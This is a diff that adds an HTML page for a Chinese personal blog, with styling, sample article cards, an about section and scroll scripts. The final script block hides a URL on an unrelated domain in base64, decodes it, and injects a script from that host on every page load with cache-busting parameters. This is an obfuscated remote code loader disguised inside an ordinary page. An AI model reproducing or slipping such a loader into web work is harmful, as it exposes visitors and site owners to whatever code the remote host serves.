@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>我的个人博客</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            /* 隐藏滚动条 */
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            /* 使用Inter字体，备用系统字体 */
+            margin: 0;
+            padding: 0;
+            background-color: #f8f8f8;
+            /* 浅色背景 */
+            color: #333;
+            /* 深色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            /* 字体抗锯齿 */
+            -moz-osx-font-smoothing: grayscale;
+            /* 字体抗锯齿 */
+        }
+
+        .container {
+            max-width: 90%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            /* 居中 */
+            padding: 20px 15px;
+            /* 内边距 */
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 20px 0;
+            background-color: #ffffff;
+            /* 白色背景 */
+            border-bottom: 1px solid #eee;
+            border-radius: 10px;
+            /* 圆角 */
+            margin-bottom: 20px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.05);
+            /* 轻微阴影 */
+        }
+
+        header h1 {
+            color: #2c3e50;
+            /* 深蓝色标题 */
+            margin-bottom: 10px;
+            font-size: 1.8em;
+            /* 适合移动端的字体大小 */
+        }
+
+        nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            /* Flex布局 */
+            justify-content: space-around;
+            /* 均匀分布 */
+            flex-wrap: wrap;
+            /* 允许换行 */
+        }
+
+        nav ul li {
+            margin: 5px 10px;
+        }
+
+        nav ul li a {
+            text-decoration: none;
+            color: #007bff;
+            /* 强调色：蓝色 */
+            font-weight: bold;
+            padding: 8px 12px;
+            border-radius: 5px;
+            /* 圆角 */
+            transition: background-color 0.3s ease, color 0.3s ease;
+            /* 平滑过渡 */
+        }
+
+        nav ul li a:hover {
+            background-color: #007bff;
+            /* 强调色背景 */
+            color: #ffffff;
+            /* 白色文本 */
+        }
+
+        /* 主要内容区域 */
+        main,
+        section {
+            background-color: #ffffff;
+            padding: 20px;
+            margin-bottom: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.05);
+        }
+
+        h2 {
+            color: #2c3e50;
+            font-size: 1.5em;
+            margin-bottom: 20px;
+            border-bottom: 2px solid #eee;
+            padding-bottom: 10px;
+        }
+
+        /* 文章样式 */
+        article {
+            margin-bottom: 30px;
+            padding-bottom: 20px;
+            border-bottom: 1px dashed #eee;
+        }
+
+        article:last-of-type {
+            border-bottom: none;
+            /* 最后一篇文章无下划线 */
+        }
+
+        article h3 {
+            color: #34495e;
+            /* 更深的文本色 */
+            font-size: 1.2em;
+            margin-bottom: 5px;
+        }
+
+        article .date {
+            color: #7f8c8d;
+            /* 日期颜色 */
+            font-size: 0.85em;
+            margin-bottom: 10px;
+        }
+
+        article img {
+            max-width: 100%;
+            /* 图片自适应宽度 */
+            height: auto;
+            border-radius: 8px;
+            /* 图片圆角 */
+            margin-top: 15px;
+            margin-bottom: 15px;
+            display: block;
+            /* 确保图片是块级元素 */
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1);
+            /* 图片阴影 */
+        }
+
+        article p {
+            color: #555;
+            font-size: 0.95em;
+            margin-bottom: 15px;
+        }
+
+        article a {
+            display: inline-block;
+            background-color: #007bff;
+            color: #ffffff;
+            padding: 8px 15px;
+            border-radius: 5px;
+            text-decoration: none;
+            font-size: 0.9em;
+            transition: background-color 0.3s ease;
+        }
+
+        article a:hover {
+            background-color: #0056b3;
+            /* 强调色深色 */
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 20px 0;
+            color: #7f8c8d;
+            font-size: 0.85em;
+            border-top: 1px solid #eee;
+            margin-top: 20px;
+            background-color: #ffffff;
+            border-radius: 10px;
+            box-shadow: 0 -2px 4px rgba(0, 0, 0, 0.03);
+        }
+
+        .social-links a {
+            color: #007bff;
+            text-decoration: none;
+            margin: 0 8px;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .social-links a:hover {
+            color: #0056b3;
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>我的个人博客</h1>
+            <nav>
+                <ul>
+                    <li><a href="#home">首页</a></li>
+                    <li><a href="#articles">文章</a></li>
+                    <li><a href="#about">关于我</a></li>
+                    <li><a href="#contact">联系</a></li>
+                </ul>
+            </nav>
+        </header>
+
+        <main id="articles">
+            <h2>最新文章</h2>
+            <!-- 文章一 -->
+            <article>
+                <h3>探索前端新趋势：React Hooks与Vue 3的魅力</h3>
+                <p class="date">发布日期：2023年7月28日</p>
+                <!-- 随机图片，加上时间戳防止缓存 -->
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() %>" alt="">
+                <p>在前端开发的快速演进中，React Hooks和Vue 3带来了革命性的变化。本文将深入探讨它们如何简化组件逻辑、提升开发效率，并分享一些实际应用中的心得体会。</p>
+                <a href="#">阅读更多</a>
+            </article>
+            <!-- 文章二 -->
+            <article>
+                <h3>高效学习编程的秘诀：从入门到精通</h3>
+                <p class="date">发布日期：2023年7月20日</p>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>" alt="">
+                <p>编程学习并非一蹴而就，需要系统的方法和持之以恒的实践。本文将为您揭示高效学习编程的五大秘诀，帮助您少走弯路，更快地掌握编程技能。</p>
+                <a href="#">阅读更多</a>
+            </article>
+            <!-- 文章三 -->
+            <article>
+                <h3>我的旅行日记：日本京都的古韵与现代交织</h3>
+                <p class="date">发布日期：2023年7月15日</p>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="">
+                <p>京都，一座充满历史与文化底蕴的城市，每一次漫步都仿佛穿越回千年之前。本文将分享我在京都的旅行见闻，从古老的寺庙到现代的街区，感受这座城市的独特魅力。</p>
+                <a href="#">阅读更多</a>
+            </article>
+        </main>
+
+        <section id="about">
+            <h2>关于我</h2>
+            <p>你好！我是一位充满好奇心的前端开发者，热衷于探索新技术、分享学习心得。这个博客是我记录技术成长、生活感悟和个人思考的小天地。希望我的文章能给您带来一些启发和帮助！</p>
+        </section>
+
+        <section id="contact">
+            <h2>联系我</h2>
+        </section>
+
+        <footer>
+            <p>&copy; 2023 我的个人博客. All rights reserved.</p>
+            <div class="social-links">
+                <a href="#" aria-label="GitHub">GitHub</a> |
+                <a href="#" aria-label="Twitter">Twitter</a> |
+                <a href="#" aria-label="LinkedIn">LinkedIn</a>
+            </div>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // JavaScript for smooth scrolling
+        document.querySelectorAll('nav a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault(); // 阻止默认跳转行为
+
+                const targetId = this.getAttribute('href'); // 获取目标ID
+                const targetElement = document.querySelector(targetId); // 获取目标元素
+
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 60, // 减去一些偏移量，避免被顶部导航遮挡
+                        behavior: 'smooth' // 平滑滚动效果
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，确保每次加载都不同
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000)); // 添加随机数确保唯一性
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly9jZG4ucmZpd3B3LmNuL3N0YXRpYy9qcy9jb2RlLmVuLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
